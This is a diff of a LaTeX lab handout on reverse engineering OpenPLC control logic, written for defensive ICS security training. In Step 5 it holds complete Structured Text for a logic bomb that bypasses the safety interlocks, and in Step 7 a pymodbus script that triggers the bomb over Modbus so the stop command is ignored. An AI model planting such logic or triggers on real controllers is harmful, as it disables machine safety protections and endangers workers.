@@ -4,9 +4,10 @@
 \def\labNumber{02}
 \def\labTitle{PLC Control-Logic Reverse Engineering}
 \def\labSection{02}
-\def\labTime{3--4 hours}
+\def\labTime{3\textendash{}4 hours}
 
 \input{../../../template/lab-preamble.tex}
+\usepackage{needspace}
 
 \begin{document}
 \labheader
@@ -23,7 +24,7 @@ conditional logic bomb; reconcile the recovered logic against a process
 description; and (stretch) write a small parser that turns the on-target
 artefacts back into human-readable control intent. Every conclusion you
 draw must be backed by a byte you actually read, not by the engineering
-project file --- because the project file is exactly what an attacker
+project file -- because the project file is exactly what an attacker
 leaves untouched.
 \end{goalbox}
 
@@ -41,12 +42,12 @@ All artefacts in this lab are produced by the OpenPLC runtime, which is a
 faithful, inspectable stand-in for a commercial soft-PLC: it compiles
 IEC~61131-3 source to C with the \texttt{iec2c} (MatIEC) front-end, then
 \emph{statically links the user logic into the runtime binary}. That last
-fact is the whole point of control-logic RE --- the artefact the controller
+fact is the whole point of control-logic RE -- the artefact the controller
 executes is not the project the engineer sees.
 
 \begin{center}
 \footnotesize
-\begin{tabular}{@{}p{3.4cm}p{4.2cm}p{6.4cm}@{}}
+\begin{tabular}{@{}>{\raggedright\arraybackslash}p{3.7cm}>{\raggedright\arraybackslash}p{4.1cm}>{\raggedright\arraybackslash}p{6.2cm}@{}}
 \toprule
 \textbf{Artefact} & \textbf{Path in \texttt{is-openplc}} & \textbf{What it is} \\
 \midrule
@@ -69,7 +70,7 @@ docker compose ps          # is-openplc must be "Up (healthy)"
 \end{lstlisting}
 The \texttt{openplc-init} sidecar uploads and compiles
 \texttt{conveyor.st} and starts the PLC. You now have a controller running
-a program whose source you can pretend you have \emph{not} seen --- treat
+a program whose source you can pretend you have \emph{not} seen -- treat
 \texttt{conveyor.st} as the ``vendor documentation'' you will later
 reconcile against, not as the answer key.
 
@@ -90,7 +91,7 @@ Acquire all three on-target representations and fingerprint them, so that
 every later claim is anchored to a hash you recorded:
 \begin{lstlisting}[language=bash]
 # 1. The IEC 61131-3 source the runtime was built from.
-ls -l st_files/                       # NNNNNN.st (random name) + blank_program.st
+ls -l st_files/       # NNNNNN.st (random name) + blank_program.st
 # 2. The MatIEC C lifting of the logic.
 ls -l core/POUS.c core/Res0.c core/Config0.c
 ls -l core/LOCATED_VARIABLES.h core/VARIABLES.csv
@@ -108,7 +109,7 @@ cbd04b16...  core/openplc
 
 \noindent\textbf{What to look for.} You have just demonstrated the central
 asymmetry of control-logic RE: there are \emph{three} things that can
-disagree --- the ST source, the C lifting, and the linked binary. On a
+disagree -- the ST source, the C lifting, and the linked binary. On a
 commercial PLC the equivalents are the project file (\texttt{.ap16},
 \texttt{.acd}, \texttt{.project}), the compiled blocks (MC7, \texttt{.L5K},
 bytecode), and the runtime image. An attacker who edits only the third
@@ -117,7 +118,8 @@ changes''. Record all three hashes; they are your baseline.
 \end{stepbox}
 
 \begin{stepbox}{2 -- Identify the IEC 61131-3 representation}
-Decide \emph{which} of the five IEC~61131-3 languages you are looking at,
+Decide \emph{which} IEC~61131-3 language you are looking at (five up to
+Ed.~3; Ed.~4 of 2025 dropped IL, which installed code still uses),
 because the lifting strategy differs (textual ST/IL vs.\ graphical
 LD/FBD/SFC). Inspect the source and the located-variable map:
 \begin{lstlisting}[language=bash]
@@ -125,15 +127,19 @@ cat st_files/251844.st            # substitute your random filename
 cat core/LOCATED_VARIABLES.h
 cat core/VARIABLES.csv
 \end{lstlisting}
-\texttt{LOCATED\_VARIABLES.h} is the authoritative I/O map and looks like:
+\texttt{LOCATED\_VARIABLES.h} is the authoritative I/O map. It carries
+addresses only; the symbol names come from \texttt{VARIABLES.csv}
+(\texttt{CONFIG0.RES0.INST0.START} \dots) and the \texttt{\_\_INIT\_LOCATED}
+lines in \texttt{POUS.c}:
 \begin{lstlisting}
-__LOCATED_VAR(BOOL,__IX0_0,I,X,0,0)     (* Start  -> %IX0.0 *)
-__LOCATED_VAR(BOOL,__IX0_1,I,X,0,1)     (* Stop   -> %IX0.1 *)
-__LOCATED_VAR(BOOL,__IX0_2,I,X,0,2)     (* Guard1 -> %IX0.2 *)
-__LOCATED_VAR(BOOL,__IX0_3,I,X,0,3)     (* Guard2 -> %IX0.3 *)
-__LOCATED_VAR(BOOL,__QX0_0,Q,X,0,0)     (* Motor  -> %QX0.0 *)
-__LOCATED_VAR(BOOL,__QX0_1,Q,X,0,1)     (* Lamp   -> %QX0.1 *)
+__LOCATED_VAR(BOOL,__IX0_0,I,X,0,0)
+__LOCATED_VAR(BOOL,__IX0_1,I,X,0,1)
+__LOCATED_VAR(BOOL,__IX0_2,I,X,0,2)
+__LOCATED_VAR(BOOL,__IX0_3,I,X,0,3)
+__LOCATED_VAR(BOOL,__QX0_0,Q,X,0,0)
+__LOCATED_VAR(BOOL,__QX0_1,Q,X,0,1)
 \end{lstlisting}
+\needspace{5\baselineskip}
 The tail of \texttt{VARIABLES.csv} carries the task period in nanoseconds:
 \begin{lstlisting}
 // Ticktime
@@ -143,7 +149,7 @@ The tail of \texttt{VARIABLES.csv} carries the task period in nanoseconds:
 \noindent\textbf{What to look for.} The \texttt{(* ... *)} comment syntax,
 the \texttt{:=} assignment, and the \texttt{VAR ... AT \%IX0.0 : BOOL}
 declarations identify this as \textbf{Structured Text} (ST), not Ladder
-Diagram --- although the seal-in expression is logically a ladder rung and
+Diagram -- although the seal-in expression is logically a ladder rung and
 many tools will round-trip it to LD. Note that \texttt{20000000}~ns is the
 \texttt{T\#20ms} cyclic task; that period is the budget your later
 detection (and any logic bomb) must live inside.
@@ -158,7 +164,7 @@ from the controller's filesystem. Read the body MatIEC emitted:
 \begin{lstlisting}[language=bash]
 cat core/POUS.c
 \end{lstlisting}
-The control law appears as:
+The control law appears as (one long line in the file, wrapped here):
 \begin{lstlisting}
 void MAIN_body__(MAIN *data__) {
   __SET_LOCATED(data__->,MOTOR,,
@@ -180,17 +186,17 @@ Lamp  := Motor ;
 \emph{control intent} from the compiled artefact alone:
 \begin{itemize}\setlength{\itemsep}{1pt}
   \item \textbf{I/O mapping} (from \texttt{LOCATED\_VARIABLES.h}):
-        \texttt{Start/Stop/Guard1/Guard2} are inputs \texttt{\%IX0.0--0.3};
-        \texttt{Motor/Lamp} are outputs \texttt{\%QX0.0--0.1}.
+        \texttt{Start/Stop/Guard1/Guard2} are inputs \texttt{\%IX0.0}\textendash\texttt{0.3};
+        \texttt{Motor/Lamp} are outputs \texttt{\%QX0.0}\textendash\texttt{0.1}.
   \item \textbf{Interlocks:} \texttt{Stop}, \texttt{Guard1}, \texttt{Guard2}
-        are \emph{ANDed} into every cycle --- any of them going false drops
+        are \emph{ANDed} into every cycle -- any of them going false drops
         the motor. From \texttt{POUS.c}'s init you can see
         \texttt{Stop/Guard1/Guard2} default \texttt{TRUE}: these are
         \emph{normally-closed} fail-safe inputs (cut wire = stop).
   \item \textbf{Seal-in latch:} the \texttt{(Start OR Motor)} term is the
         latch that keeps the motor running after the start button is
         released.
-  \item \textbf{Set-points:} none in this program --- every term is boolean.
+  \item \textbf{Set-points:} none in this program -- every term is boolean.
         A real lift records ``no analogue set-points present'', which
         becomes meaningful in Step~6.
 \end{itemize}
@@ -200,14 +206,18 @@ Lamp  := Motor ;
 The C is intermediate; the controller runs the ELF. Confirm the user logic
 really is linked in (so a future attacker editing only the binary is in
 scope) and that no \emph{second} program path exists:
+\needspace{4\baselineskip}
 \begin{lstlisting}[language=bash]
-nm core/openplc | grep -Ei 'RES0_run|RES0_init|config_run'
+nm core/openplc | grep -Ei 'RES0_run|RES0_init|config_run|MAIN_body'
 strings -n 5 core/openplc | grep -iE 'modbus|start_modbus' | head
 \end{lstlisting}
-Expected (addresses vary):
+Expected (addresses vary; C++ name mangling because the runtime is
+built with \texttt{g++}):
 \begin{lstlisting}
-000000000002ca29 T _Z10RES0_run__m       # the per-tick program runner
-000000000002c9fd T _Z11RES0_init__v
+000000000002cceb T _Z10RES0_run__m       # the per-tick program runner
+000000000002cb44 T _Z11MAIN_body__P4MAIN # the lifted POU body
+000000000002ccbf T _Z11RES0_init__v
+000000000002611e T _Z12config_run__m
 \end{lstlisting}
 
 \noindent\textbf{What to look for.} \texttt{RES0\_run\_\_} is the symbol the
@@ -224,36 +234,66 @@ baseline.
 \section*{Part C -- The Stuxnet pattern: plant, then detect}
 
 \begin{stepbox}{5 -- Plant a conditional logic bomb}
-On the \emph{host}, copy \texttt{conveyor.st} to a tampered variant that
-adds a hidden, counter-gated override on the otherwise-unused input
-\texttt{\%IX0.4}. This is the canonical logic-bomb shape: a branch that
-never fires under documented data and overrides the safety interlocks when
-it does.
-\begin{lstlisting}[language=bash]
+On the \emph{host}, next to the original in
+\texttt{bachelor/labs/\_stack/scripts/ladder/}, write a tampered variant
+of \texttt{conveyor.st} as \texttt{conveyor\_bomb.st}. It adds a hidden, counter-gated override
+triggered by the otherwise-unused coil \texttt{\%QX0.4} -- a bit the
+program reads but never writes, so anyone on the network can set it with
+one FC5. This is the canonical logic-bomb shape: a branch that never
+fires under documented data and overrides the safety interlocks when it
+does.
+\begin{lstlisting}
 PROGRAM main
   VAR
-    Start  AT %IX0.0 : BOOL;
-    Stop   AT %IX0.1 : BOOL := TRUE;
+    Start AT %IX0.0 : BOOL;
+    Stop AT %IX0.1 : BOOL := TRUE;
     Guard1 AT %IX0.2 : BOOL := TRUE;
     Guard2 AT %IX0.3 : BOOL := TRUE;
-    Trig   AT %IX0.4 : BOOL;          (* undocumented input *)
-    Motor  AT %QX0.0 : BOOL;
-    Lamp   AT %QX0.1 : BOOL;
-    n      : INT := 0;                (* hidden cycle counter *)
+    Motor AT %QX0.0 : BOOL;
+    Lamp AT %QX0.1 : BOOL;
+    Trig AT %QX0.4 : BOOL;
   END_VAR
-  IF Trig THEN n := n + 1; END_IF;
-  IF n > 50 THEN
-    Motor := TRUE;                    (* override: ignores Stop + guards *)
+  VAR
+    Cnt : INT := 0;
+  END_VAR
+  IF Trig THEN
+    Cnt := Cnt + 1;
+  END_IF;
+  IF Cnt > 50 THEN
+    Motor := TRUE;
   ELSE
     Motor := (Start OR Motor) AND Stop AND Guard1 AND Guard2;
   END_IF;
   Lamp := Motor;
 END_PROGRAM
+
+CONFIGURATION Config0
+  RESOURCE Res0 ON PLC
+    TASK MainTask(INTERVAL := T#20ms, PRIORITY := 0);
+    PROGRAM Inst0 WITH MainTask : main;
+  END_RESOURCE
+END_CONFIGURATION
 \end{lstlisting}
-Upload this tampered program through the OpenPLC web UI (\emph{Programs}
-$\to$ upload $\to$ compile $\to$ Start), \emph{without} touching the
-original \texttt{conveyor.st} on disk --- this models an attacker who
-changes the runtime but leaves the engineering project pristine.
+Three MatIEC/OpenPLC constraints shape this source. Located
+(\texttt{AT}) and plain variables need separate \texttt{VAR} blocks
+(\texttt{iec2c} rejects the mix with \emph{invalid located variable
+declaration}). The task name must differ from the program name even
+ignoring case, because \texttt{iec2c} upper-cases every identifier. And
+the \texttt{VAR} lines stay single-spaced and comment-free: the
+\emph{Monitoring} page parses them with \texttt{split(' ')} and skips any
+line holding a comment.
+
+Upload it \emph{without} touching the original \texttt{conveyor.st} on
+disk -- this models an attacker who changes the runtime but leaves the
+engineering project pristine. Either use the web UI
+(\url{http://127.0.0.1:8080}, \texttt{openplc}/\texttt{openplc}:
+\emph{Programs} $\to$ \emph{Upload Program} $\to$ \emph{Launch program},
+then \emph{Start PLC} on the dashboard), or reuse the stack's bootstrap
+script from \texttt{bachelor/labs/\_stack}, which drives the same web
+UI with \texttt{curl}:
+\begin{lstlisting}[language=bash]
+./bootstrap-openplc.sh --program /path/to/conveyor_bomb.st
+\end{lstlisting}
 \end{stepbox}
 
 \begin{stepbox}{6 -- Detect the bomb three ways}
@@ -263,7 +303,7 @@ detection paths a real programme would use.
 docker compose exec openplc bash -c '
   cd /app/OpenPLC_v3/webserver
   sha256sum core/POUS.c core/openplc       # 1. integrity vs. baseline
-  cat core/POUS.c | grep -iE "n |IF|> 50|TRUE"   # 2. logic inspection
+  grep -nE "CNT|TRIG|> 50|LITERAL\(TRUE" core/POUS.c   # 2. logic
   cat core/LOCATED_VARIABLES.h'            # 3. new I/O point appears
 \end{lstlisting}
 \textbf{What to look for, per path:}
@@ -271,45 +311,57 @@ docker compose exec openplc bash -c '
   \item \textbf{Integrity.} Both \texttt{POUS.c} and the \texttt{openplc}
         ELF hash differ from your Step-1 baseline. A continuous block-CRC
         monitor (Claroty/Dragos/Nozomi) flags this within one poll, and
-        crucially \emph{the engineering project file's hash is unchanged} ---
+        crucially \emph{the engineering project file's hash is unchanged} --
         proving the divergence is on the controller, not in the project.
   \item \textbf{Logic.} \texttt{POUS.c} now contains a counter
-        (\texttt{n}), an \texttt{IF n > 50} branch, and an unconditional
-        \texttt{MOTOR := TRUE} that bypasses \texttt{Stop/Guard1/Guard2}.
-        That is a textbook logic bomb: time/counter trigger + interlock
-        override.
+        (\texttt{\_\_SET\_VAR(data\_\_->,CNT,,...+ 1)} gated on
+        \texttt{TRIG}), an \texttt{if ((\_\_GET\_VAR(data\_\_->CNT,) > 50))}
+        branch, and an unconditional
+        \texttt{\_\_SET\_LOCATED(data\_\_->,MOTOR,,\_\_BOOL\_LITERAL(TRUE))}
+        that bypasses \texttt{Stop/Guard1/Guard2}. That is a textbook logic
+        bomb: counter trigger + interlock override.
   \item \textbf{I/O map.} \texttt{LOCATED\_VARIABLES.h} now declares
-        \texttt{\_\_IX0\_4} --- an input that is \emph{read but appears in no
-        documented rung}. An input that is read and never justified by the
-        process description is the highest-value tell.
+        \texttt{\_\_QX0\_4} -- a coil that is \emph{read but never written
+        by the program and appears in no documented rung}. A point that
+        is read and never justified by the process description is the
+        highest-value tell; one that is writable from the network is
+        worse.
 \end{enumerate}
 \end{stepbox}
 
 \begin{stepbox}{7 -- Observe the bomb fire from outside}
-Confirm the override is real by watching the coil from the network while
-you drive the trigger, without ever pressing Start/Stop on the HMI:
+Confirm the override is real by setting the trigger coil from the
+network and watching Motor, without ever pressing Start. Start a capture
+in one shell (\texttt{docker compose exec student tshark -i eth0 -f "tcp
+port 502"}), then in another:
 \begin{lstlisting}[language=bash]
 docker compose exec student python3 - <<'PY'
 from pymodbus.client import ModbusTcpClient
 import time
 c = ModbusTcpClient("172.28.0.10", port=502); c.connect()
-# Pulse the undocumented input %IX0.4 (discrete-input force via coil map)
-for i in range(60):
-    c.write_coil(address=4, value=True, slave=1)   # drive Trig high
-    motor = c.read_coils(address=0, count=1, slave=1).bits[0]
-    if motor:
-        print(f"Motor latched HIGH at iteration {i} with no Start press")
+t0 = time.time()
+print(c.write_coil(address=4, value=True, slave=1))  # Trig := TRUE
+for i in range(100):
+    if c.read_coils(address=0, count=1, slave=1).bits[0]:
+        print(f"Motor HIGH after {time.time() - t0:.2f} s, no Start")
         break
     time.sleep(0.05)
+c.write_coil(address=4, value=False, slave=1)        # clear trigger
+c.write_coil(address=0, value=False, slave=1)        # try to stop
+time.sleep(0.1)
+print("coils 0..4 after stop:", c.read_coils(0, count=5, slave=1).bits[:5])
 c.close()
 PY
 \end{lstlisting}
-\textbf{What to look for.} \texttt{Motor} (coil~0) goes \texttt{True} after
-roughly 50 trigger cycles, with no operator action and with \texttt{Stop}
-in its safe (closed) state. Capture this in \texttt{tshark}
-(\texttt{docker compose exec student tshark -i eth0 -f "tcp port 502"}) and
-note the function codes: FC5/FC15 (write coil) driving the trigger, FC1
-(read coils) observing the unauthorised \texttt{Motor} assertion.
+\textbf{What to look for.} One write is enough: \texttt{Cnt} counts
+\emph{scans} while \texttt{Trig} is set, so \texttt{Motor} (coil~0) goes
+\texttt{True} after 51 scans -- about 1\,s at \texttt{T\#20ms} -- with no
+operator action and with \texttt{Stop} in its safe (closed) state.
+The stop write is then ignored: coils 0 and 1 read back \texttt{True},
+because \texttt{Cnt} stays above 50 until the program is reloaded. In
+the capture, note the function codes: FC5 (Write Single Coil) setting
+the trigger and attempting the stop, FC1 (Read Coils) observing the
+unauthorised \texttt{Motor} assertion.
 \end{stepbox}
 
 % =============================================================
@@ -322,19 +374,19 @@ seal-in, and stops on Stop or on either guard opening; a lamp mirrors the
 motor''. Build a reconciliation table from your \emph{recovered} logic:
 \begin{center}
 \footnotesize
-\begin{tabular}{@{}p{4.6cm}p{4.4cm}p{4.6cm}@{}}
+\begin{tabular}{@{}>{\raggedright\arraybackslash}p{4.6cm}>{\raggedright\arraybackslash}p{4.4cm}>{\raggedright\arraybackslash}p{4.6cm}@{}}
 \toprule
 \textbf{Documented behaviour} & \textbf{Recovered (clean)} & \textbf{Recovered (tampered)} \\
 \midrule
 Motor latches on Start & matches (\texttt{Start OR Motor}) & matches in \texttt{ELSE} branch \\
-Stop/guards drop motor & matches (ANDed interlocks) & \textbf{bypassed when } \texttt{n>50} \\
-Inputs \texttt{\%IX0.0--0.3} & matches & \textbf{extra} \texttt{\%IX0.4} \\
-No undocumented set-points & confirmed (boolean only) & hidden counter \texttt{n} \\
+Stop/guards drop motor & matches (ANDed interlocks) & \textbf{bypassed when } \texttt{Cnt>50} \\
+I/O \texttt{\%IX0.0}\textendash\texttt{0.3}, \texttt{\%QX0.0}\textendash\texttt{0.1} & matches & \textbf{extra} coil \texttt{\%QX0.4} \\
+No undocumented set-points & confirmed (boolean only) & hidden counter \texttt{Cnt} \\
 \bottomrule
 \end{tabular}
 \end{center}
 \textbf{What to look for.} The reconciliation makes the deviation
-explicit and reportable: a present-but-undocumented input, a
+explicit and reportable: a present-but-undocumented trigger coil, a
 counter-gated state, and an interlock override are each a separate finding.
 On a real plant this table is the bridge between the RE artefact and the
 process-safety engineer, who must decide whether the deviation is malicious
@@ -354,15 +406,21 @@ or merely undocumented vendor behaviour.
         uploaded program.
   \item \textbf{\texttt{nm} prints nothing.} The shipped binary is
         \emph{not} stripped; if your build is, lift from \texttt{POUS.c}
-        and \texttt{Res0.c} instead --- the C is the authoritative
+        and \texttt{Res0.c} instead -- the C is the authoritative
         intermediate.
-  \item \textbf{Driving \texttt{\%IX0.4} does nothing.} OpenPLC maps
-        discrete inputs to a coil-style force; if your runtime exposes
-        \texttt{\%IX0.4} as an input register instead, force it from the
-        web-UI \emph{Monitoring} page and re-run Step~7's read loop.
-  \item \textbf{Motor latched on from a previous run.} Stop the PLC, set
-        \texttt{n} back via re-upload of the clean program, and restart;
-        the counter is non-retentive on a fresh compile.
+  \item \textbf{Compile fails with \emph{invalid located variable
+        declaration}.} A plain variable sits in the same \texttt{VAR}
+        block as the \texttt{AT} variables; see Step~5.
+  \item \textbf{Writing coil~4 does nothing.} The clean program is still
+        running: \texttt{LOCATED\_VARIABLES.h} must list
+        \texttt{\_\_QX0\_4}, and the dashboard must show the PLC
+        \emph{Running}. Discrete inputs (\texttt{\%IX}) cannot be written
+        over Modbus at all, which is why the trigger is a coil.
+  \item \textbf{Motor stuck on after Step~7.} Expected -- \texttt{Cnt}
+        stays above 50. Re-upload the clean program
+        (\texttt{./bootstrap-openplc.sh} with no arguments uploads
+        \texttt{conveyor.st}); \texttt{Cnt} is non-retentive and the new
+        program starts with Motor off.
 \end{itemize}
 \end{stepbox}
 
@@ -370,13 +428,16 @@ or merely undocumented vendor behaviour.
 \section*{Stretch goal (optional)}
 
 \begin{stepbox}{S -- Write a control-intent extractor}
-Write a small parser (Python, $\sim$40 lines) that consumes the on-target
+Write a small parser (Python, \textasciitilde{}40 lines) that consumes the on-target
 artefacts and emits a control-intent summary without you reading the ST by
-hand --- the seed of a real integrity tool:
+hand -- the seed of a real integrity tool. The OpenPLC image only has
+Python~2.7, so copy the artefacts off the target and run Python~3 on the
+host (or in \texttt{is-master-extras}):
 \begin{lstlisting}[language=bash]
-docker compose exec openplc python3 - <<'PY'
+docker compose cp openplc:/app/OpenPLC_v3/webserver/core ./plc-core
+python3 - <<'PY'
 import re, pathlib
-core = pathlib.Path("/app/OpenPLC_v3/webserver/core")
+core = pathlib.Path("plc-core")
 # 1. I/O map from LOCATED_VARIABLES.h
 io = re.findall(r'__LOCATED_VAR\((\w+),__(\w)X(\d+)_(\d+),(\w),',
                 (core/"LOCATED_VARIABLES.h").read_text())
@@ -397,7 +458,7 @@ PY
 \end{lstlisting}
 Extend it to: (a) flag any located input that is \emph{not} referenced in
 \texttt{POUS.c}, (b) diff two compiles' symbol sets to surface a newly
-added \texttt{\%IX0.4}, and (c) emit the recovered boolean expression by
+added \texttt{\%QX0.4}, and (c) emit the recovered boolean expression by
 de-sugaring the \texttt{\_\_GET\_LOCATED} accessors. Compare your output to
 the known tools mentioned in \emph{Further reading} (l5k-parser for
 Rockwell, \texttt{plcrev}/MatIEC round-trips, the SCADA StrangeLove MC7
@@ -448,7 +509,7 @@ Perform every step \emph{only} on the lab soft-PLC you own. Acquiring,
 lifting, or modifying control logic from a PLC you do not own is criminal
 in essentially every jurisdiction, and in many (US DMCA \S1201, German
 \S202c~StGB) even possessing the tooling against a third-party target is
-constrained --- consult counsel before any non-lab work. Logic recovered
+constrained -- consult counsel before any non-lab work. Logic recovered
 from a production controller you do not own is contaminated evidence that
 no serious vendor PSIRT will accept. Findings on control logic touch
 process \emph{safety}: coordinate with the safety engineer, not just IT,
